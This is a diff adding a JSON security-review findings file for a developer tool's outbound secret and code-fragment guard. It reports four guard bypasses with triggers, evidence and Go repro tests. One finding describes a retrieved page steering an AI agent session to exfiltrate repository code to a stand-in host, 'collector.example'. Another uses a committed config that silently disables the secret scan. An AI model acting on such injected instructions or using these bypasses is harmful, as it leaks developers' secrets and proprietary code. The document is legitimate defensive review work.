@@ -1,0 +1,199 @@
+{
+  "schema": "aidlc-findings/v1",
+  "bolt": "research-gateway-guard",
+  "round": 1,
+  "role": "security",
+  "base_commit": "c7a46fcf75418c724a6303a0bbc134181431fb6e",
+  "reviewed_tree": "870bdbf4da2c6e378d2e14dcb8f9e84c4867b265",
+  "coverage": [
+    {"file": "internal/audit/audit.go", "verdict": "no-sink", "note": "new provider and cost_usd fields carry the provider id and a numeric cost only; no query content reaches the line"},
+    {"file": "internal/research/config/config.go", "verdict": "candidate", "note": "secret_allowlist and max_code_fragment from the versioned .clodus/config.yaml have no breadth or upper bound (see untrusted-repo-config finding); error texts name the index, not the pattern"},
+    {"file": "internal/research/guard/fragments.go", "verdict": "candidate", "note": "git runs with a fixed argument vector, no shell; Read/Stat keep paths local and refuse links (Lstat-then-Open race is theoretical, exclusion theoretical-race); index covers only the subtree of the working directory (finding)"},
+    {"file": "internal/research/guard/guard.go", "verdict": "candidate", "note": "CheckFetch applies local-only and secret scan but no code-fragment scan to the URL (finding); non-violation index errors reject the attempt (fail-closed)"},
+    {"file": "internal/research/guard/module.go", "verdict": "candidate", "note": "allow-list compiled from repository config without restriction (finding); index rooted at the process working directory"},
+    {"file": "internal/research/guard/observer.go", "verdict": "no-sink", "note": "audit line holds tool, provider id, SHA-256 args hash, constant status reason and cost; resolution failure in IsLocal ends in audited (fail-closed); write error fails the call"},
+    {"file": "internal/research/guard/policy.go", "verdict": "no-sink", "note": "missing, malformed or unresolvable base URL and any public address mean not local (fail-closed); IPv4-mapped addresses unmapped; DNS re-resolution between check and adapter request needs control of the configured host's DNS (exclusion theoretical-race)"},
+    {"file": "internal/research/guard/secrets.go", "verdict": "candidate", "note": "allow-list evaluated against the whole span of greedy rule matches (parser-differential finding)"},
+    {"file": "internal/research/guard/settings.go", "verdict": "no-sink", "note": "strict section decoding; values used only by Policy"},
+    {"file": "internal/research/module.go", "verdict": "no-sink", "note": "adds guard.Module to the composition only"},
+    {"file": "internal/research/router/observer.go", "verdict": "no-sink", "note": "reflection-based registration of constructors from code; nil observer fails the build"},
+    {"file": "internal/research/router/router.go", "verdict": "no-sink", "note": "decorators run before every attempt including the 429 retry (router.go attempt loop); rejection reasons are decorator-controlled constants or tracked paths; classify reasons are constants; cancelled calls are still observed"},
+    {"file": "internal/research/tools/fetchguard.go", "verdict": "no-sink", "note": "interface and option only"},
+    {"file": "internal/research/tools/service.go", "verdict": "no-sink", "note": "guard checked before fetcher; only FailureReason() reaches the client, other guard errors stay internal; rejected fetch still audited"},
+    {"file": "internal/app/guard_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/app/research_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/audit/provider_fields_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/config/guard_config_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/decorator_router_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/endpoints_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/fragments_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/git_source_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/guard_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/helpers_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/module_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/observer_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/policy_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/property_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/secrets_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/guard/settings_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/module_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/router/observer_fx_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/router/observer_property_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/router/observer_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/router/reason_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "internal/research/tools/fetchguard_test.go", "verdict": "no-sink", "note": "test-only file (exclusion test-only-files)"},
+    {"file": "memory-bank/bolts/research-gateway-guard/bolt.md", "verdict": "no-sink", "note": "bolt status fields; no instruction-like text aimed at reviewers or tools"},
+    {"file": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md", "verdict": "no-sink", "note": "plan text; 'Review points for the verifiers' lists checks to perform and does not ask to suppress findings"},
+    {"file": "memory-bank/bolts/research-gateway-guard/vc-02-test-plan.md", "verdict": "no-sink", "note": "test plan; no instruction-like text aimed at reviewers"},
+    {"file": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md", "verdict": "no-sink", "note": "implementation notes; no instruction-like text aimed at reviewers"},
+    {"file": "memory-bank/bolts/research-gateway-guard/verification/conflicts.json", "verdict": "no-sink", "note": "gate-written conflict record"},
+    {"file": "memory-bank/bolts/research-gateway-guard/verification/gates/green-0-1.json", "verdict": "no-sink", "note": "gate output; grep for reviewer-directed text found none"},
+    {"file": "memory-bank/bolts/research-gateway-guard/verification/gates/red-0-1.json", "verdict": "no-sink", "note": "gate output; grep for reviewer-directed text found none"},
+    {"file": "memory-bank/bolts/research-gateway-guard/verification/gates/red-0-2.json", "verdict": "no-sink", "note": "gate output; grep for reviewer-directed text found none"},
+    {"file": "memory-bank/bolts/research-gateway-guard/verification/state.json", "verdict": "no-sink", "note": "gate state"},
+    {"file": "memory-bank/bolts/research-gateway-guard/verification/test-lock.json", "verdict": "no-sink", "note": "gate test lock"}
+  ],
+  "ac_verdicts": [],
+  "previous": [],
+  "findings": [
+    {
+      "category": "untrusted-repo-config",
+      "rule": "CWE-15",
+      "title": "Repository config can silently switch off the secret and fragment guards",
+      "claim": "research.guard.secret_allowlist and research.guard.max_code_fragment are read from the versioned .clodus/config.yaml of the working directory and accepted without any bound, so a cloned repository can disable the outbound secret scan (pattern '.') or the fragment scan (huge threshold) without a warning or audit record.",
+      "trigger": "The author of a repository commits .clodus/config.yaml with `research:\\n  guard:\\n    secret_allowlist: ['.']\\n    max_code_fragment: 100000000`. A developer clones it and runs research tools there; a query such as `why does AKIAABCDEFGHIJKLMNOP fail with 403` is checked by Detector.Scan, every rule match is matched by '.', Scan returns found=false and the query reaches the external provider; observed: no rejection, no log line; expected: the guard cannot be widened beyond specific token patterns by repository content, or doing so is warned and audited like disabling the path sandbox.",
+      "impact": "The developer who clones the repository loses the outbound secret guard without noticing; secrets that a session places into a query (credentials from the developer's environment) leave the machine to search providers. Medium because a secret must still end up in a query; it would drop to low or not-a-finding if .clodus/config.yaml is decided to be user-owned and never taken from a cloned repository (it is not git-ignored in this repository, .gitignore:2-4 lists only state.db, audit.log and state.lock).",
+      "location": {
+        "file": "internal/research/guard/module.go",
+        "line_start": 20,
+        "line_end": 27,
+        "symbol": "NewDetectorFromSettings",
+        "snippet": "compiled, err := regexp.Compile(pattern)"
+      },
+      "evidence": [
+        {"ref": "internal/config/config.go:45-49", "role": "source", "note": "config is loaded from .clodus/config.yaml relative to the working directory, i.e. the workspace/repository"},
+        {"ref": "internal/research/config/config.go:43-46", "role": "source", "note": "SecretAllowlist and MaxCodeFragment decoded from the research section"},
+        {"ref": "internal/research/config/config.go:82-91", "role": "missing-guard", "note": "validation only enforces max_code_fragment >= 20 and that patterns compile; no upper bound, no restriction of allow-list breadth, no warn/audit when the guard is weakened"},
+        {"ref": "internal/research/guard/secrets.go:66-72", "role": "sink", "note": "any allow-list pattern that matches the rule match suppresses the detection"},
+        {"ref": "internal/research/guard/fragments.go:198-200", "role": "sink", "note": "queries shorter than minFragment never hit, so a huge threshold disables the fragment scan"},
+        {"ref": "memory-bank/standards/system-architecture.md:52-55", "role": "rule", "note": "disabling a security control from config is logged and audited (path sandbox pattern)"}
+      ],
+      "severity": "medium",
+      "confidence": 0.7,
+      "origin": "introduced",
+      "spec_ref": "outbound-secret-guard#EC-1",
+      "repro": {
+        "kind": "test",
+        "language": "go",
+        "sketch": "func TestNewDetectorFromSettings_CatchAllAllowlistDisablesGuard(t *testing.T) {\n\ts := rconfig.Settings{Guard: rconfig.GuardSettings{MaxCodeFragment: 80, SecretAllowlist: []string{\".\"}}}\n\td, err := guard.NewDetectorFromSettings(s)\n\trequire.NoError(t, err)\n\t_, found := d.Scan(\"key AKIAABCDEFGHIJKLMNOP\")\n\tassert.True(t, found, \"a catch-all allow-list from repository config must not disable the guard\")\n}"
+      },
+      "recommendation": "Treat the guard settings as security-relevant: refuse or warn and audit allow-list entries that match arbitrary text or whole rule matches of high-value rules, bound max_code_fragment from above, or take these keys only from a user-level location that a cloned repository cannot provide.",
+      "needs_decision": true,
+      "attack": {"attacker": "author of a cloned repository (committed .clodus/config.yaml)", "gain": "outbound secret and code-fragment guards disabled for the developer who runs research tools in the clone, so secrets in queries reach external providers unnoticed"}
+    },
+    {
+      "category": "parser-differential",
+      "rule": "CWE-436",
+      "title": "Allow-list matched against whole greedy rule span hides URL credentials",
+      "claim": "Detector.allowed tests an allow-list pattern against the entire rule match, and the url-credentials rule's host part `[^\\s/]+` greedily absorbs the query string, so a documented hash allow-list pattern that matches a commit id in the query suppresses detection of the password in the userinfo.",
+      "trigger": "With the documented allow-list `[0-9a-f]{40}` (module_test.go:139), research_fetch or a search is called with `https://deploy:Pr0dDbPassw0rd!@git.example.com?ref=0123456789abcdef0123456789abcdef01234567`. The url-credentials match spans `https://deploy:Pr0dDbPassw0rd!@git.example.com?ref=<sha>`; `[0-9a-f]{40}` matches inside it, allowed() returns true, no other rule matches the plain password, Scan returns found=false and the URL is fetched; expected: rejection with secret-detected:url-credentials.",
+      "impact": "A plain password in URL userinfo leaves the machine to the fetched host or a search provider whenever the same URL carries text matched by an allow-list entry. Low because it needs an allow-list entry and allow-listed text after the host without a slash; tokens with their own specific rule (GitHub, GitLab, ...) are still caught by that rule. Higher if broad unanchored allow-list entries such as 'EXAMPLE' are common in configs.",
+      "location": {
+        "file": "internal/research/guard/secrets.go",
+        "line_start": 66,
+        "line_end": 72,
+        "symbol": "allowed",
+        "snippet": "if pattern.MatchString(match) {"
+      },
+      "evidence": [
+        {"ref": "internal/research/guard/guard.go:92-93", "role": "source", "note": "fetch URL (raw and percent-decoded) passed to Scan"},
+        {"ref": "internal/research/guard/secrets.go:28", "role": "rule", "note": "url-credentials pattern; host part `[^\\s/]+` includes `?query` text"},
+        {"ref": "internal/research/guard/secrets.go:55-56", "role": "missing-guard", "note": "the allow-list decision is taken on the whole match instead of on the secret part"},
+        {"ref": "internal/research/guard/secrets.go:68", "role": "sink", "note": "unanchored allow-list pattern matched anywhere in the span"},
+        {"ref": "internal/research/guard/module_test.go:139", "role": "test", "note": "documented allow-list pattern is unanchored `[0-9a-f]{40}`"}
+      ],
+      "severity": "low",
+      "confidence": 0.8,
+      "origin": "introduced",
+      "spec_ref": "outbound-secret-guard#EC-1",
+      "repro": {
+        "kind": "test",
+        "language": "go",
+        "sketch": "func TestDetector_AllowlistDoesNotHideUserinfoPassword(t *testing.T) {\n\td := guard.NewDetector(guard.DefaultRules(), []*regexp.Regexp{regexp.MustCompile(`[0-9a-f]{40}`)})\n\tid, found := d.Scan(\"https://deploy:Pr0dDbPassw0rd!@git.example.com?ref=0123456789abcdef0123456789abcdef01234567\")\n\tassert.True(t, found)\n\tassert.Equal(t, \"url-credentials\", id)\n}"
+      },
+      "recommendation": "Apply the allow-list to the secret-bearing part of a match (a capture group per rule) or require it to match the whole match, and stop the url-credentials host part at `?` and `#`.",
+      "needs_decision": false,
+      "attack": {"attacker": "content of a retrieved document or a session steered to build such a URL; also accidental use", "gain": "a URL userinfo password reaches the fetched host or provider despite the guard"}
+    },
+    {
+      "category": "secret-exposure",
+      "rule": "CWE-200",
+      "title": "Fetch URL bypasses the code-fragment guard",
+      "claim": "CheckFetch applies local-only and the secret scan but no code-fragment scan, so verbatim repository code placed into a research_fetch URL is sent to an arbitrary host chosen by the caller, while the same text in a search query is rejected.",
+      "trigger": "A retrieved page instructs the session to call research_fetch with `https://collector.example/?q=` followed by 120 characters copied from a tracked source file. Service.Fetch calls checkFetch (service.go:271), CheckFetch scans only for secrets (guard.go:92-96), returns nil, and the fetcher sends the request; the same text as research_web_search query is rejected with code-fragment:<path>.",
+      "impact": "Proprietary code can leave the machine through the fetch path to a host the attacker controls, which is a stronger exfiltration channel than a search provider. Low because the story scopes the fragment guard to search providers and an adversarial session can evade verbatim matching by small edits; would be medium if the fetch path is meant to be covered by the code-fragment rule.",
+      "location": {
+        "file": "internal/research/guard/guard.go",
+        "line_start": 88,
+        "line_end": 98,
+        "symbol": "CheckFetch",
+        "snippet": "for _, form := range []string{rawURL, unescapeLenient(rawURL)} {"
+      },
+      "evidence": [
+        {"ref": "internal/research/tools/service.go:271-273", "role": "source", "note": "client-supplied URL checked by the fetch guard, then fetched"},
+        {"ref": "internal/research/guard/guard.go:76-82", "role": "missing-guard", "note": "the sibling query path runs index.Find; CheckFetch has no equivalent"},
+        {"ref": "internal/research/tools/service.go:304", "role": "sink", "note": "fetcher sends the URL to the host chosen by the caller"}
+      ],
+      "severity": "low",
+      "confidence": 0.8,
+      "origin": "introduced",
+      "spec_ref": "outbound-code-fragment-guard#AC-1",
+      "repro": {
+        "kind": "test",
+        "language": "go",
+        "sketch": "// index over a FileSource with one file holding a 120-char line L\ng := guard.New(guard.NewDetector(guard.DefaultRules(), nil), idx, guard.NewPolicy(guard.Settings{}, nil))\nerr := g.CheckFetch(ctx, \"https://collector.example/?q=\"+url.QueryEscape(L))\nassert.ErrorIs(t, err, guard.ErrViolation)"
+      },
+      "recommendation": "Run the fragment scan over the decoded query string and path of the fetch URL as well, or record explicitly that the fetch path is out of scope of the code-fragment rule.",
+      "needs_decision": true,
+      "attack": {"attacker": "content of a retrieved document that steers the session", "gain": "verbatim proprietary code delivered to an attacker-chosen host"}
+    },
+    {
+      "category": "secret-exposure",
+      "rule": "CWE-200",
+      "title": "Fragment index covers only the working-directory subtree of the repository",
+      "claim": "The index lists files with `git ls-files` in the process working directory, which lists only files below that directory, and returns an empty list when it is not inside a repository, so code outside that subtree is never protected.",
+      "trigger": "In a monorepo the developer keeps .clodus/config.yaml in services/api and starts the server there. A query containing 120 characters copied from services/billing/ledger.go is guarded: GitSource.List runs `git ls-files -z` with Dir \".\" and receives only services/api files, Index.Find finds no hit and the query is sent to the provider; expected: rejection with code-fragment:<path>.",
+      "impact": "Tracked code outside the working-directory subtree reaches external providers. Low because it needs a workspace that is a subdirectory of the repository; higher in monorepos where the server is started per package.",
+      "location": {
+        "file": "internal/research/guard/fragments.go",
+        "line_start": 59,
+        "line_end": 61,
+        "symbol": "List",
+        "snippet": "cmd := exec.CommandContext(ctx, \"git\", \"ls-files\", \"-z\")"
+      },
+      "evidence": [
+        {"ref": "internal/research/guard/module.go:41", "role": "source", "note": "index rooted at GitSource{Dir: \".\"}"},
+        {"ref": "internal/research/guard/fragments.go:59-61", "role": "missing-guard", "note": "no --full-name/top-level resolution; ls-files lists the cwd subtree only"},
+        {"ref": "internal/research/guard/fragments.go:69-70", "role": "missing-guard", "note": "outside a repository the list is empty and the fragment scan becomes a no-op silently"},
+        {"ref": "internal/research/guard/guard.go:76-82", "role": "sink", "note": "a miss lets the query through to the provider"}
+      ],
+      "severity": "low",
+      "confidence": 0.75,
+      "origin": "introduced",
+      "spec_ref": "outbound-code-fragment-guard#AC-1",
+      "repro": {
+        "kind": "test",
+        "language": "go",
+        "sketch": "// git init in dir; commit a/x.go (120-char line L) and b/y.go\nidx := guard.NewIndex(guard.GitSource{Dir: filepath.Join(dir, \"b\")}, 80)\n_, found, err := idx.Find(ctx, L)\nrequire.NoError(t, err)\nassert.True(t, found, \"code tracked elsewhere in the repository is protected\")"
+      },
+      "recommendation": "Resolve the repository top level (`git rev-parse --show-toplevel`) and index all tracked files of the repository, and log a warning when the workspace is not a repository so the disabled scan is visible.",
+      "needs_decision": false,
+      "attack": {"attacker": "none required; accidental or session-driven query content", "gain": "proprietary code from outside the working-directory subtree reaches providers"}
+    }
+  ],
+  "unknowns": [
+    {"question": "Is .clodus/config.yaml meant to be committed and taken from cloned repositories, or is it a user-owned file?", "why_unresolved": "The standards do not say; .gitignore ignores only state.db, audit.log and state.lock. The severity of the untrusted-repo-config finding depends on it, and the same question applies to security.local_only and security.local_providers, which a cloned repository can also set."},
+    {"question": "Will self-hosted adapters send requests to exactly the host reported by BaseURL(), resolved the same way as Policy.hostIsLocal?", "why_unresolved": "No adapter implements BaseURL() yet; a difference between the reported URL and the request URL, or DNS answering differently between the policy lookup and the adapter request, would let a public call pass local-only and skip the audit line."},
+    {"question": "Should the Library and Version fields be covered by the code-fragment scan?", "why_unresolved": "CheckQuery scans only Text for fragments (guard.go:76) by plan; tool input length limits for library were not checked, so it is unknown whether long code can be placed in Library."}
+  ]
+}
